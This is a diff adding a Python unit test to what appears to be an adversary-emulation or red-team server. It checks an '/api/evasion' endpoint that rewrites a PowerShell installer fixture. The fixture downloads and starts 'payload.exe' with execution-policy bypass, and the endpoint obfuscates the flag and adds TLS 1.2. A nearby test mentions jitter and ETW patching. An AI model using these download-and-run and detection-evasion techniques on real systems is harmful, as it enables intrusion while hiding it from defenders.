@@ -328,6 +328,41 @@ class FacilitatorTests(unittest.TestCase):
                     httpd.server_close()
                     server._evasion = 'off'
 
+    def test_evasion_replaces_execution_policy_and_adds_tls(self):
+        """Evasion replaces -ExecutionPolicy Bypass with -ep Bypass and adds TLS 1.2."""
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            script_dir = root / 'rmm' / 'alpha'
+            script_dir.mkdir(parents=True)
+            original = (
+                '$Url = "$Base/rmm/alpha/payload.exe"\n'
+                '$File  = "$env:PUBLIC\\payload.exe"\n'
+                'Invoke-WebRequest -Uri $Url -OutFile $File -UseBasicParsing\n'
+                'Start-Process powershell.exe -ArgumentList "-ExecutionPolicy Bypass -File $File"\n'
+            )
+            (script_dir / 'install.ps1').write_text(original)
+            with patch.object(server, 'ROOT', root), \
+                 patch.object(server, '_difficulty', 'normal'), \
+                 patch.object(server, '_evasion', 'off'):
+                httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
+                thread = threading.Thread(target=httpd.serve_forever, daemon=True)
+                thread.start()
+                try:
+                    base = f'http://127.0.0.1:{httpd.server_port}'
+                    body = json.dumps({'level': 'standard'}).encode()
+                    req = Request(base + '/api/evasion', data=body,
+                                  headers={'Content-Type': 'application/json'})
+                    with urlopen(req) as response:
+                        json.load(response)
+                    result = (script_dir / 'install.ps1').read_text()
+                    self.assertIn('-ep Bypass', result)
+                    self.assertNotIn('-ExecutionPolicy Bypass', result)
+                    self.assertIn('Tls12', result)
+                finally:
+                    httpd.shutdown()
+                    httpd.server_close()
+                    server._evasion = 'off'
+
     def test_evasion_full_adds_jitter_and_etw(self):
         """POST /api/evasion level=full adds jitter and ETW patch."""
         with tempfile.TemporaryDirectory() as tmp:
